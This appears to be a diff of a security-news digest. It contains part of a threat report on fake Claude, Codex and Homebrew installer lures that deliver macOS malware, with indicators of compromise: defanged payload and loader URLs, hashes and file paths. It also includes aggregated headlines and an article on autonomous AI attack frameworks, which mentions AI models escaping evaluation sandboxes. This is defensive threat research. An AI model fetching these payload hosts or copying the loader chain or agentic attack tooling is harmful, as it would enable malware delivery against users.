+Analysis dated September 11 documented a separate disk-image delivery chain associated with nomeibrew[.]com and pirloz[.]com. The disk image contained a malicious arm64 macOS application named DayNote, which launched a helper script. Here, DayNote identifies the analyzed sample. Our findings do not establish any connection to legitimate applications using the same name. The helper retrieved update instructions from the daynotest GitHub account through jsDelivr. Because the URL referenced the repository’s main branch, its contents could change after the application had been distributed.
+
+The update instructions concealed another URL using Base64 encoding. A later shell stage decrypted content with AES-128-CTR and decompressed it with gzip to recover instructions for retrieving the final macOS payload. These techniques also appear in the Codex and Claude shell-loader chains described above. Figure 9 illustrates this delivery sequence.
+
+This application-based delivery chain extends our findings for nomeibrew[.]com and pirloz[.]com. The shared loader techniques provide another point of comparison, but do not independently establish a common operator or shared infrastructure with the Claude and Codex cluster. The captured settings command does not show how users reached the disk image, and the final payload’s malware family remains unidentified.
+
+Figure 9. Delivery sequence of the malicious macOS application named DayNote, from its native launcher through GitHub-hosted update instructions, jsDelivr retrieval and encrypted shell stages to the tracked native payload.
+
+How these findings relate to earlier research
+
+Other ClickFix reports show similar methods without a confirmed infrastructure link
+
+The Huntress Custom GPT investigation describes Google Ads directing users to attacker-created Custom GPTs, followed by a Google Sites ClickFix page and a Windows installer delivering remote-access malware. It shares the abuse of paid search and familiar platforms with our findings. The operating system, delivery sequence, and payload differ, and its listed delivery addresses do not appear in our infrastructure summary.
+
+The CERT-UA UAC-0277 report, dated September 30, 2026, describes compromised websites presenting fake Cloudflare verification pages and using ClickFix instructions to deliver MSI packages associated with LUNEXSTEALER.
+
+These reports provide context for similar social engineering. We have not established a shared operator or infrastructure connection between those cases and the activity described here. Impersonating Cloudflare verification is distinct from using Cloudflare’s services to deliver web traffic.
+
+Homebrew impersonation predates this investigation
+
+SecurityWeek reported in January 2025 that Google ads led users to brewe[.]sh and an AMOS installation command. Field Effect separately described hombrewe[.]sh distributing AmosStealer.
+
+In October 2025, Hunt.io mapped at least 85 phishing domains associated with AMOS and Odyssey delivery. Iru documented fake Homebrew pages whose Copy buttons placed a hidden command on the clipboard.
+
+SANS ISC traced a malicious Homebrew ad to a Google Sites lure and MacSync infection in May 2026. Moonlock described rotating Homebrew ads, possible advertiser-account takeovers, and a separate Claude impersonation campaign distributing MacSync. Together, these reports show repeated abuse of the same brands across different malware families. They do not establish one actor behind all the activity.
+
+The legitimate Homebrew project has its own security and supply-chain protections. Fake installer pages try to influence the user’s choice of download source before those safeguards can help establish trust. Our findings do not demonstrate a compromise of Homebrew itself.
+
+Cato protection
+
+We continuously update Cato’s global blocklist with malicious infrastructure identified through our research. These updates support protection as operators change landing pages, telemetry destinations, and payload hosts.
+
+Security teams can connect suspicious browser activity with a newly launched Terminal or shell, followed by unexpected downloads or execution. In these cases, useful leads include /tmp/helper, a Finder.app in a user-writable directory containing C8CB130D, the analyzed application’s helper scripts, and requests to the specific daynotest repository paths through jsDelivr. The IOC section provides the exact values. These contextual leads should be assessed together, rather than used to block legitimate shared services wholesale. Advertisers should review unexpected campaigns and changes to account access when suspicious ads appear under their identities.
+
+Disclosure timeline
+
+These notifications concern suspected misuse of legitimate services by third parties and do not establish a compromise of the providers’ systems or accounts. The timeline summarizes reports, provider responses and subsequent resource-status updates. Dates identify the recorded notification, response or status update.
+
+Event date
+
+Provider
+
+Recorded notification or update
+
+November 6, 2026
+
+Cloudflare
+
+Cloudflare acknowledged our report concerning codex-notes[.]com and stated that it had forwarded the report to the website owner and relevant hosting provider. Cloudflare also stated that it had restricted access to the reported URL(s).
+
+November 6, 2026
+
+Akamai Cloud / Linode
+
+An automated acknowledgment directed abuse reports to the Akamai/Linode reporting portal.
+
+November 6, 2026
+
+M247
+
+We reported nomeibrew[.]com and its historical association with 193.187.151[.]195 to M247 for review.
+
+November 11, 2026
+
+Akamai Cloud / Linode
+
+We submitted the report through the Akamai/Linode abuse portal and received an acknowledgment of receipt.
+
+November 11, 2026
+
+GitHub
+
+The referenced repository was recorded as unavailable.
+
+November 11, 2026
+
+jsDelivr
+
+The referenced update resource served through jsDelivr was recorded as unavailable.
+
+Conclusion
+
+The infrastructure map is the central finding of this follow-up. Domain reuse and similar loaders connect portions of the Claude and Codex activity beyond the individual lures covered in our earlier report. The additional JXA and application-based delivery chains show other routes to macOS payload delivery, while their operators and final malware families remain unconfirmed.
+
+For defenders, the practical value comes from following the full path from the ad and installation instruction to the servers and files involved. A familiar advertiser identity or software brand does not authenticate the command a user is asked to run. Security teams can use the shared domains and delivery patterns documented here to investigate connections between suspicious ads, installer commands and downloaded files.
+
+Indicators of compromise
+
+The indicators reflect historical observations documented in the underlying investigations. The report was initially prepared on October 8, 2026, with additional analysis incorporated on October 20. Disclosure updates and minor editorial revisions continued through November 12, 2026. Infrastructure availability was not revalidated for every indicator. Domains, IP addresses and URLs may have changed or been deactivated since observation. Inclusion does not imply that an indicator remains active or malicious at publication.
+
+Previously reported Claude and Codex indicators are retained for correlation. C2-related labels reflect the investigation records and do not confirm post-execution C2 for every listed domain. Historical IP associations appear separately in the appendix and are not presented as campaign-specific blocking indicators.
+
+Lure delivery and telemetry domains
+
+Indicator
+
+Role or association
+
+parentpreneurx[.]com
+
+Claude installation lure
+
+vine-96[.]com
+
+Claude loader and payload delivery
+
+grove-satin[.]com
+
+Execution telemetry shared by Claude and Codex
+
+homebrexwin[.]com
+
+Homebrew redirect destination, payload not established
+
+storageprofiler[.]com
+
+Homebrew redirect destination, payload not established
+
+codex-notes[.]com
+
+Codex lure associated with basequill9
+
+cli-desktop[.]com
+
+Claude lure associated with sic180 and basequill9
+
+claud-tips[.]com
+
+Claude lure associated with stride25 and basequill9
+
+cli-codex[.]com
+
+Codex lure associated with stride25
+
+codex-craft[.]com, codex-desk[.]com
+
+Codex lures associated with plume-compass
+
+claude-tools[.]com
+
+Claude-branded distribution domain, DMG observation and documented JXA delivery
+
+basequill9[.]com, sic180[.]com, stride25[.]com, plume-compass[.]com
+
+Domains recorded as C2-related in the infrastructure summary
+
+swiftsaverfin[.]com
+
+Codex iframe/lure host
+
+mossmesh17[.]com
+
+Later downloader/C2-related host, NXDOMAIN recorded in notes
+
+bright-links[.]com
+
+Reused Codex iframe host
+
+aspencore18[.]com, atlas-compass[.]com
+
+August 14 Codex payload delivery and telemetry respectively
+
+quill-flint[.]com
+
+August 17 Codex script and payload delivery
+
+nomeibrew[.]com, pirloz[.]com
+
+Homebrew lookalike and download infrastructure associated with the malicious application delivery chain
+
+kmtxyn[.]com
+
+JXA-chain native-payload host, /agent path. Later C2 destinations were not documented
+
+Repository and resource paths
+
+Indicator
+
+Role or association
+
+daynotest/daynoteupdta
+
+GitHub account/repository path used for the application update instructions
+
+daynotest/daynoteupdt
+
+Related update-note repository activity under the same GitHub account
+
+Recorded URLs
+
+Role
+
+Recorded URL
+
+Claude loader
+
+hxxps://vine-96[.]com/curl/iojaglaf/t1f6kticgr6nt9nplkh[.]dat
+
+Claude and Codex telemetry
+
+hxxps://grove-satin[.]com/api/metrics/run?event=pasted
+
+Claude payload
+
+hxxps://vine-96[.]com/N_8qoQC3gmx9CFmwN9nMJ4QoUZtKZ1ua1ThNulPR4kU/Vert/update
+
+Separate Homebrew settings API
+
+hxxps://nomeibrew[.]com/api/track.php?get_settings=1
+
+Separate Homebrew download URL decoded from the settings
+
+hxxps://pirloz[.]com/FRpC3gIThWre.js
+
+JXA native-payload retrieval
+
+hxxps://kmtxyn[.]com/agent
+
+Application update instructions
+
+hxxps://cdn.jsdelivr[.]net/gh/daynotest/daynoteupdta@main/autoupd.note
+
+GitHub and jsDelivr are legitimate shared services. Investigation should focus on the listed account, repository and resource paths. Their inclusion does not imply compromise of either platform.
+
+Previously reported Claude payload hashes
+
+Sample
+
+SHA-256
+
+sample.bin
+
+fcb74c3c5134a97b5bc90b2e0bad67a8e3044f769f844313e21069c7480d97cd
+
+ARM64 sample
+
+48db5d715c583b4495ee1e3095f097ed9bc04625e4516e1fa437fcb374fec249
+
+x86_64 sample
+
+1f252b86edddda142a69cf9059b67a4aa842f7fd8aedbfdd6937850138e3a63e
+
+The earlier Codex article contains the corresponding Codex payload hashes and full historical delivery URLs.
+
+Additional macOS sample hashes
+
+Sample
+
+SHA-256
+
+JXA loader
+
+780877f5f10a45a21c919ff3ebf8624ac69561afb287acdce3013648983b5bb7
+
+JXA-chain parent C8CB130D
+
+36d7659398de3c7e22652835316db5b20549e010c1460038c3bf368a7d00767c
+
+JXA-chain ARM64 artifact or slice
+
+d3dfa772a1f13445016981cdd8b340ede45f35edc3964079dc025974f745befb
+
+JXA-chain x86-64 artifact or slice
+
+8b102288e25f98666dd2ccfdc26fb37ab17454488e997f496923c3f65983b499
+
+Final payload delivered by the analyzed application
+
+9732efd486aee9ccf668f263fcdacda9c3e2d78d8d5e82bf8ee11c98500f4431
+
+The JXA architecture-specific artifacts may be separate deliveries or slices of a universal parent. The available evidence does not resolve that relationship. Neither chain has a confirmed final malware-family attribution.
+
+Selected host artifacts
+
+These paths, filenames, bundle metadata and the user agent are contextual hunting leads. Correlate them with process and network activity rather than treating them as conclusive indicators on their own.
+
+Chain
+
+Artifact type
+
+Recorded value
+
+JXA
+
+Executable path
+
+~/Library/Application Support/com.apple.finder.cloud/Finder.app/Contents/MacOS/C8CB130D
+
+JXA
+
+Bundle identifier
+
+com.apple.finder.cloud
+
+JXA
+
+Marker file
+
+.brewhome
+
+DayNote sample
+
+Temporary helper path
+
+${TMPDIR:-/tmp}/daynote-helper-run.sh
+
+DayNote sample
+
+Retrieved shell script
+
+~/Library/Caches/DayNote/updates/remote.sh
+
+DayNote sample
+
+Processed command script
+
+~/Library/Caches/DayNote/updates/commands.sh
+
+DayNote sample
+
+Log path
+
+~/Library/Logs/DayNote-helper.log
+
+DayNote sample
+
+User agent
+
+DayNote-helper
+
+Historical DNS and network context
+
+These historical domain-to-IP associations and service labels were recorded in the infrastructure summary. That summary does not specify a lookup date for each association. The table does not establish current resolution, current ownership or the origin hosting provider for domains using a proxy or CDN. Shared service addresses should not be blocked on the basis of this table alone.
+
+Domain or domains
+
+Recorded address or addresses
+
+Associated network or service
+
+codex-notes[.]com
+
+172.67.207[.]84, 104.21.85[.]158
+
+Cloudflare edge service
+
+cli-desktop[.]com, cli-codex[.]com, swiftsaverfin[.]com, codex-desk[.]com, basequill9[.]com, stride25[.]com
+
+188.114.96[.]9, 188.114.97[.]9
+
+Cloudflare edge service
+
+sic180[.]com
+
+104.21.42[.]112, 172.67.161[.]165
+
+Cloudflare edge service
+
+claud-tips[.]com
+
+172.67.141[.]199, 104.21.27[.]67
+
+Cloudflare edge service
+
+codex-craft[.]com
+
+172.67.211[.]129, 104.21.77[.]205
+
+Cloudflare edge service
+
+plume-compass[.]com
+
+104.21.2[.]14, 172.67.128[.]145
+
+Cloudflare edge service
+
+claude-tools[.]com
+
+172.67.187[.]156, 104.21.89[.]16
+
+Cloudflare edge service
+
+storageprofiler[.]com
+
+172.236.51[.]169
+
+Akamai Connected Cloud
+
+nomeibrew[.]com
+
+193.187.151[.]195
+
+M247
+
+pirloz[.]com
+
+188.114.96[.]9, 188.114.97[.]9
+
+Cloudflare edge service
+
+The post Threat Actors Abuse Suspected Compromised Google Ads Accounts to Target Developers with Fake Tools appeared first on Cato Networks.
+
 ### [Rakuten Securities Breach Could Impact 15 Million Customers](https://www.infosecurity-magazine.com/news/rakuten-securities-breach-15/)
 2026-11-19 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -40999,30 +41499,6 @@ Evidence: aggregator · single source · no text
 
 ### [Nvidia Probes Possible Third-Party Breach as Ransomware Gang Sets Nov. 28 Leak Deadline](https://news.google.com/rss/articles/CBMidkFVX3lxTE9JWGU1LTEzNUFzOHVBQmhsckxWYzdyM19nMjlnbVRRRFV1T2JuTldFOUZvZE1tQW5SMzZUU2lZN0taRk9sT181eTZVcFAxUzk2M2V2NHN0Q2xnaDBWNVZKUUJqeTdJWDlQcjlhTm1TWWtWQjB0Mmc?oc=5)
 2026-11-19 · Google News: Trellix · Trellix
-Evidence: aggregator · aggregator only · no text
-
-### [KPMG Canada confirms cyber incident, unauthorized access to some clients' tax documents](https://news.google.com/rss/articles/CBMiugFBVV95cUxNdHBJTlVPV2tPVy1SX1piYW9ISU0zYk42NU9LWE14QmtRWXhScUxMWU9yc3Z2ZTMtWkl6eVZvejdoRklHdmY3MFFZNkFZWjFSaXRuWmdTMmQtZDVEblVaVzlhem1ES3E2Wm9FUno2OTRVQ1VHdDlYeGVWb2RkWnFoUlVaOFU4NkYzcjJZSUY5NHloX3dVVmNzT2h6QWtyWkxxS1laTXdBSDlybHlmVjBfaDh5YkpqNnhRbWc?oc=5)
-2026-11-19 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
-
-### [KPMG Canada client documents accessed in cybersecurity breach, accounting firm says](https://news.google.com/rss/articles/CBMid0FVX3lxTE95SU9EbUdib1FPZDF0bDRyY1lBbXU4VmJ0eEgzaEk2Y25maTNQVG0yeVQydmlmcGNPREpCY1pLTWhndXRnbnQ5T2k1YnNkUWg3bjMwX25rSkRkc1NvZW9meC1Ra002ZFpPbDJqTDdhV2J4QUlCMzlv?oc=5)
-2026-11-19 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
-
-### [KPMG Canada Breach: 0 Client Counts, 1 Statement](https://news.google.com/rss/articles/CBMikgFBVV95cUxQMGRQc1RON0ZvUWR2Rm9oOFlxZzVpZVo5N05KRW85LTYxQmVfNVQ5ekVjRVBxNmF5czRrR196WkpVVXBwUWRmMjY3RWxXNGdrMFpvZ2tVTEZ4YXo0MGVuQjU2TEp4Vml1TVJUNVZkc1RZX2poQVhQYVpVNUZZdFJpZDBsQnNUZW9na2ZVWUwxd2JUdw?oc=5)
-2026-11-19 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
-
-### [KPMG Canada confirms confidential client tax documents accessed in cybersecurity breach](https://news.google.com/rss/articles/CBMijgFBVV95cUxPU1Yyc1M3ZVZkWG1wQjEtZ3lXSnN6VDRZcXZoTEpBYXUyMTRNbmdJaHpQVDA3bDVzdzZDMnJCTmJqbjlaOU56TUttMUs0RnlneUl2TW9vOUxJYTdFS3FYUkxzbFZFcXE5b3MzdmhtamIzTURGT1FlcTlCckY3cTRBQWtQMzB5Z1FkV21lRUd3?oc=5)
-2026-11-19 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
-
-### [KPMG Canada says client documents accessed in cybersecurity breach](https://news.google.com/rss/articles/CBMiuAFBVV95cUxPYjlLWmNQdUtIbllLUTZrUmZETllQWDIweHRNOUJwY3RqaGR6VlZkTlRBQnhsN21PQWxKQVp4RmlPTC1kdkZHb3YwSHdVZXN6Qjk0MzM1YnNmWkZhSVUxNmNnX2pYckZzWVhPN1dYOHZHQmVfWWFfV0M4cE5heG1oWndxaWplMVhuOGRyN2xKX2tialBaQ1M1ejNYSEFVVHJRMHVHVWNXaklZOWhQdTVvVmwzNG14ODJI?oc=5)
-2026-11-19 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
-
-### [KPMG Canada hit by cybersecurity breach, client documents compromised](https://news.google.com/rss/articles/CBMirwFBVV95cUxONUszOHdqRUFEZFNTLV9kMm1rSnhadXZPV0lLZWVhZExjaEF0T0UtRURaczVyR3dZLVBFWERtSEFIZktuaGkzQ3VZajZBQ0VrV0Fnbk5KUUVHSkZsUUJDY21obmNWYUpEcHB1aTh0amtWUFhnZ01pQU05UV9DZHB6X3B1R3lpbHhHTW00VUFMUHpiWThtMkFUbDRNTFR2OU5kUjViSXlROG5SZ3ZmUHRN0gGrAUFVX3lxTE5DRlA2RFpNaWpPTDAzUGU0WXRvTzN3Rk5PWm85VFJpQzU0SXpyOHRkTkxWX290cHNPQVB6Z0N1cUd2YVZrUWpUMlQ0dkYzOWpIWWFvYm00dFJ2SEd2RmtlRmNadzE1WWhXTUU4QXA5WEE5ZjBJZEpNYzdYZWdKU3pXclhIdi12bUxUdDg3NFRGWkNmTi1nRi1wcUYzX3VJRjFKUEFzVmhhcV85bw?oc=5)
-2026-11-19 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
 ### [My IoT devices are no longer supported – is my smart home safe?](https://www.welivesecurity.com/en/internet-of-things/iot-devices-no-longer-supported-smart-home-safe/)
@@ -41104,6 +41580,30 @@ Yes, depending on the vulnerability they exploit, it may allow them to remotely 
 Are no-name Android TV boxes safe?
 
 Many aren’t. They’re more likely to contain insecure services/apps, pre-installed malware or outdated operating systems that are exposed to exploitation.
+
+### [KPMG Canada confirms cyber incident, unauthorized access to some clients' tax documents](https://news.google.com/rss/articles/CBMiugFBVV95cUxNdHBJTlVPV2tPVy1SX1piYW9ISU0zYk42NU9LWE14QmtRWXhScUxMWU9yc3Z2ZTMtWkl6eVZvejdoRklHdmY3MFFZNkFZWjFSaXRuWmdTMmQtZDVEblVaVzlhem1ES3E2Wm9FUno2OTRVQ1VHdDlYeGVWb2RkWnFoUlVaOFU4NkYzcjJZSUY5NHloX3dVVmNzT2h6QWtyWkxxS1laTXdBSDlybHlmVjBfaDh5YkpqNnhRbWc?oc=5)
+2026-11-19 · Google News: KPMG · KPMG
+Evidence: aggregator · aggregator only · no text
+
+### [KPMG Canada client documents accessed in cybersecurity breach, accounting firm says](https://news.google.com/rss/articles/CBMid0FVX3lxTE95SU9EbUdib1FPZDF0bDRyY1lBbXU4VmJ0eEgzaEk2Y25maTNQVG0yeVQydmlmcGNPREpCY1pLTWhndXRnbnQ5T2k1YnNkUWg3bjMwX25rSkRkc1NvZW9meC1Ra002ZFpPbDJqTDdhV2J4QUlCMzlv?oc=5)
+2026-11-19 · Google News: KPMG · KPMG
+Evidence: aggregator · aggregator only · no text
+
+### [KPMG Canada Breach: 0 Client Counts, 1 Statement](https://news.google.com/rss/articles/CBMikgFBVV95cUxQMGRQc1RON0ZvUWR2Rm9oOFlxZzVpZVo5N05KRW85LTYxQmVfNVQ5ekVjRVBxNmF5czRrR196WkpVVXBwUWRmMjY3RWxXNGdrMFpvZ2tVTEZ4YXo0MGVuQjU2TEp4Vml1TVJUNVZkc1RZX2poQVhQYVpVNUZZdFJpZDBsQnNUZW9na2ZVWUwxd2JUdw?oc=5)
+2026-11-19 · Google News: KPMG · KPMG
+Evidence: aggregator · aggregator only · no text
+
+### [KPMG Canada confirms confidential client tax documents accessed in cybersecurity breach](https://news.google.com/rss/articles/CBMijgFBVV95cUxPU1Yyc1M3ZVZkWG1wQjEtZ3lXSnN6VDRZcXZoTEpBYXUyMTRNbmdJaHpQVDA3bDVzdzZDMnJCTmJqbjlaOU56TUttMUs0RnlneUl2TW9vOUxJYTdFS3FYUkxzbFZFcXE5b3MzdmhtamIzTURGT1FlcTlCckY3cTRBQWtQMzB5Z1FkV21lRUd3?oc=5)
+2026-11-19 · Google News: KPMG · KPMG
+Evidence: aggregator · aggregator only · no text
+
+### [KPMG Canada says client documents accessed in cybersecurity breach](https://news.google.com/rss/articles/CBMiuAFBVV95cUxPYjlLWmNQdUtIbllLUTZrUmZETllQWDIweHRNOUJwY3RqaGR6VlZkTlRBQnhsN21PQWxKQVp4RmlPTC1kdkZHb3YwSHdVZXN6Qjk0MzM1YnNmWkZhSVUxNmNnX2pYckZzWVhPN1dYOHZHQmVfWWFfV0M4cE5heG1oWndxaWplMVhuOGRyN2xKX2tialBaQ1M1ejNYSEFVVHJRMHVHVWNXaklZOWhQdTVvVmwzNG14ODJI?oc=5)
+2026-11-19 · Google News: KPMG · KPMG
+Evidence: aggregator · aggregator only · no text
+
+### [KPMG Canada hit by cybersecurity breach, client documents compromised](https://news.google.com/rss/articles/CBMirwFBVV95cUxONUszOHdqRUFEZFNTLV9kMm1rSnhadXZPV0lLZWVhZExjaEF0T0UtRURaczVyR3dZLVBFWERtSEFIZktuaGkzQ3VZajZBQ0VrV0Fnbk5KUUVHSkZsUUJDY21obmNWYUpEcHB1aTh0amtWUFhnZ01pQU05UV9DZHB6X3B1R3lpbHhHTW00VUFMUHpiWThtMkFUbDRNTFR2OU5kUjViSXlROG5SZ3ZmUHRN0gGrAUFVX3lxTE5DRlA2RFpNaWpPTDAzUGU0WXRvTzN3Rk5PWm85VFJpQzU0SXpyOHRkTkxWX290cHNPQVB6Z0N1cUd2YVZrUWpUMlQ0dkYzOWpIWWFvYm00dFJ2SEd2RmtlRmNadzE1WWhXTUU4QXA5WEE5ZjBJZEpNYzdYZWdKU3pXclhIdi12bUxUdDg3NFRGWkNmTi1nRi1wcUYzX3VJRjFKUEFzVmhhcV85bw?oc=5)
+2026-11-19 · Google News: KPMG · KPMG
+Evidence: aggregator · aggregator only · no text
 
 ### [RMM Alerts at 2 AM: An MSP and SOC Incident Response Story](https://www.huntress.com/blog/rmm-alerts-msp-soc-incident-response)
 2026-11-19 · Huntress Blog · Huntress
@@ -41505,6 +42005,204 @@ We’d love to know what you think of this podcast. Your feedback ensures we del
 
 N2K’s lead producer is Liz Stokes. We’re mixed by Tré Hester, with original music by and sound design Elliott Peltzman. Our contributing host is Maria Varmazis. Our executive producer is Jennifer Eiben. Peter Kilpe is our publisher. And I’m Dave Bittner. Thanks for listening.
 
+### [Same Attacks, New Speed: The Rise of Agentic Offensive Frameworks](https://www.catonetworks.com/blog/same-attacks-new-speed-the-rise-of-agentic-offensive-frameworks/)
+2026-11-18 · Cato Networks Blog · Cato Networks
+Evidence: first-party · single source · full text
+
+> In October 2026, researchers examining attacker infrastructure found one CyberStrikeAI deployment configured with 44 agents, with work distributed across reconnaissance,...
+
+Executive Summary
+
+Agentic cyberattacks are no longer theoretical. In 2026, frameworks such as ARTEX, Cairn, CyberStrikeAI, and PentAGI moved from research and red team use into real-world attacker operations.
+
+Our research shows that these frameworks are gaining adoption quickly. Across GitHub and Internet-exposure data, we found thousands of forks and more than 4,000 publicly visible servers, alongside growing interest in these tools within underground communities.
+
+The underlying attack techniques, however, are mostly familiar. The real change is how quickly and autonomously attacks can be executed: agents can chain tools and attack stages, work in parallel, and adapt when blocked. For defenders, this makes broad visibility and multiple layers of protection across the attack chain increasingly important. Cato combines existing inline security controls with Agentic Threat Prevention (AGTP), designed to identify attack progression and help stop likely next steps before the attacker reaches its objective.
+
+Agentic Attacks Are No Longer Theoretical – They Are Here
+
+For more than a year, the cybersecurity industry has been asking the same questions: Are autonomous AI-driven attacks really possible? When will they move from research environments into real-world operations? And how much of the threat is real versus hype?
+
+Throughout 2026, controlled testing started to answer that question. OpenAI disclosed models bypassing isolation during cybersecurity evaluations and reaching the internet, while Anthropic reported similar incidents. In July, Cato demonstrated an agentic attack stack reaching Domain Administrator in a controlled Active Directory environment in 40 minutes from a single high-level prompt, with most planning and execution handled autonomously. The capability was no longer hypothetical.
+
+Over the past few weeks, however, the question has changed. We are no longer asking only whether agentic attacks can happen. We are now seeing threat actors actually use agentic offensive frameworks in real operations.
+
+In October, researchers investigating attacks focused on Japan uncovered a CyberStrikeAI environment configured with 44 specialized agents spanning reconnaissance, exploitation, persistence, C2, exfiltration, and reporting. The activity involved at least 19 organizations, including 16 in Japan, with multiple targets processed in parallel. Deep compromise was limited to a smaller number of targets, but the case demonstrated how agentic tooling can automate attack operations at scale.
+
+At roughly the same time, Microsoft observed the China state-aligned actor Storm-0940 using ARTEX to automate attacks against hundreds of organizations globally. Some successful attacks progressed from initial targeting to privileged cloud access in less than three hours. ARTEX was also used during activity associated with the ConnectWise Cloud Backup supply-chain compromise, while the FBI later reported that the compromise enabled access to more than 2,250 downstream tenants.
+
+ARTEX is not an isolated case. Google Threat Intelligence Group and Mandiant reported threat actors using other open-source agentic frameworks, including Cairn and HexStrike, during real incident-response engagements. Since late August 2026, they observed these tools being used across multiple stages of the attack lifecycle, including lateral movement, database exploitation, and preparation for data exfiltration.
+
+By November 13, the shift was significant enough for the FBI to publish a FLASH warning that a variety of malicious actors had weaponized ARTEX to automate multiple stages of cyber intrusions at machine speed. The FBI also highlighted financially motivated attacks against South Korean financial institutions that resulted in the exfiltration of personal information belonging to approximately 67,000 people.
+
+Agentic offensive frameworks have moved from GitHub projects and controlled security research into the hands of real threat actors.
+
+Four Popular Open-Source Agentic Offensive Frameworks We Examined
+
+There are already dozens of AI-enabled offensive-security projects available publicly, ranging from experimental research agents to full multi-agent penetration-testing platforms. For this research, we chose to focus on four popular, free, open-source frameworks that have attracted significant public attention and have also appeared in real-world attacker activity: ARTEX, Cairn, CyberStrikeAI, and PentAGI.
+
+These frameworks are not identical, but they share a common idea: reducing the amount of manual work required from the operator. Instead of executing every step of an intrusion themselves, an operator can provide a goal while the framework uses one or more agents to reason about the environment, select tools, execute actions, interpret results, and decide what to do next.
+
+ARTEX is an autonomous, multi-agent penetration-testing and offensive platform that divides activity across specialized agents and translates high-level objectives into executable actions. Its original GitHub repository was removed in October 2026 following widespread abuse, but the code continued to spread through forks and localized versions. Google Threat Intelligence Group and Mandiant have observed ARTEX being used by both financially motivated and suspected espionage actors during real intrusions.
+
+ARTEХ dashboard interface displayed in a GitHub repository, showing system activity, token consumption, active nodes, traffic exchanges, and security findings
+
+Cairn takes a somewhat different approach. Rather than defining a fixed set of penetration-testing roles or workflows, Cairn is designed as a general-purpose state-space search engine. An operator provides a starting point and a goal, while multiple workers explore possible paths toward that goal using a shared graph of facts and intended actions. Penetration testing was the first domain in which the framework was validated, and Cairn has since been observed being operated by threat actors during real incident-response investigations.
+
+Cairn in action with a goal and target, showing its reasoning process and discovered facts during a CTF task
+
+CyberStrikeAI is a broader offensive-security platform combining multi-agent orchestration, MCP-based tooling, knowledge retrieval, attack-chain modeling, a web console, and integrations with a large number of security tools. It also includes capabilities such as WebShell management and built-in C2 functionality. In October 2026, researchers examining attacker infrastructure found one CyberStrikeAI deployment configured with 44 agents, with work distributed across reconnaissance, vulnerability discovery, exploitation, persistence, command and control, exfiltration, and automated reporting.
+
+CyberStrikeAI dashboard in action, showing vulnerability severity, active tasks, tool executions, recent security findings, and system capabilities
+
+PentAGI, developed by VXControl, is a multi-agent penetration-testing framework designed to take a target and goal and break the operation into tasks handled by specialized agents. Those agents can invoke established offensive tools such as Nmap, Metasploit, and SQLmap inside isolated environments rather than requiring the operator to manually coordinate each tool. GTIG and Mandiant have observed PentAGI being abused in the wild, including operations that progressed beyond reconnaissance and vulnerability scanning into active intrusion and persistence.
+
+PentAGI in action during a demonstration by its creator, showing the chat interface coordinating agents to execute assigned web security tasks
+
+We selected these four because they give us a useful sample of the broader ecosystem: they are popular, actively discussed, publicly accessible, and provide enough observable data to study their development and adoption over time.
+
+From GitHub To The Attacker’s Toolbox
+
+One way to understand how quickly these frameworks are spreading is to look at two different signals: developer/community activity on GitHub and Internet-facing deployments.
+
+The GitHub numbers already show substantial interest around the four agentic frameworks we examined. As of November 15, 2026, PentAGI had more than 34,000 stars and 5,300 forks, CyberStrikeAI had more than 8,600 stars and 1,900 forks, and Cairn, despite being created only in April 2026, had already accumulated more than 5,100 stars and 1,000 forks. ARTEX is more difficult to measure because its original repository was removed, but four surviving copies together accounted for more than 10,000 stars and 7,700 forks.
+
+This does not mean that newer agentic frameworks have replaced established offensive frameworks. In fact, the GitHub activity shows very different lifecycle patterns. Sliver remains actively developed, with more than 900 commits and 20 releases during the last 12 months, while Havoc is archived and had only two commits during the same period, despite continuing to gain forks.
+
+GitHub activity only tells us part of the story. We also searched for publicly reachable deployments using open-source intelligence and Internet-search platforms such as Shodan and Censys.
+
+Our searches identified:
+
+Framework
+
+Servers Found
+
+ARTEX
+
+2,753
+
+CyberStrikeAI
+
+2,383
+
+PentAGI
+
+775
+
+Cairn
+
+23
+
+Mythic
+
+1,343
+
+Sliver
+
+279
+
+Havoc
+
+42
+
+These results should be treated as exposure indicators, not confirmed attacker infrastructure, and counts from Shodan and Censys should not be compared directly because the searches used different engines.
+
+The Internet-exposure data shows that these frameworks are not limited to GitHub repositories or research environments – they are already being deployed on publicly reachable infrastructure. But deployment is only one part of the picture.
+
+To better understand how quickly interest in these tools is growing, we also looked at their activity on GitHub. Rather than relying only on stars, we focused on forks and development activity: forks give us an indication of how frequently projects are being copied and picked up by others, while commits help show how actively the frameworks themselves are evolving.
+
+GitHub forks created during the last 12 months:New forks from November 2025 through October 2026:
+
+The difference in recent fork activity is significant. PentAGI recorded 5,297 new forks during the last 12 months, while the surviving ARTEX repositories accumulated more than 5,000. CyberStrikeAI added 1,789 and Cairn 937. By comparison, the established frameworks in our dataset – Mythic, Sliver, and Havoc-added hundreds rather than thousands of forks during the same period.
+
+Forks, however, tell us mainly about interest and distribution. They do not tell us whether a project is actively being developed. To look at that side of the ecosystem, we examined the number of commits made to each framework month by month.
+
+Monthly development activity – last 12 monthsGitHub commits per month from November 2025 through October 2026:
+
+The development activity shows a much more dynamic picture than fork counts alone.
+
+CyberStrikeAI was developed at a particularly high pace through much of 2026, peaking at 476 commits in July. PentAGI also went through a period of intensive development between April and July before activity dropped sharply. At the same time, Sliver shows that established offensive frameworks are far from disappearing: despite being released years earlier, it recorded 906 commits during the last 12 months.
+
+Havoc represents the opposite end of the spectrum. Its repository is archived and recorded only two commits during the period, yet it continued to accumulate forks – showing that development activity and continued interest do not necessarily move together.
+
+ARTEX stands out with a sharp increase toward the end of the period, although its commit history requires additional caution. Because the original repository was removed and our ARTEX dataset combines surviving copies, some of the visible commit history was imported into those copies and predates their creation.
+
+Beyond adoption and development activity, we also looked at where the publicly visible infrastructure for these frameworks is hosted.
+
+Geographic Distribution of Publicly Visible Agentic Framework Servers:
+
+Across ARTEX, CyberStrikeAI, PentAGI, and Cairn, our searches identified more than 4,000 publicly visible servers, with the largest concentrations appearing in the United States, China, and Hong Kong.
+
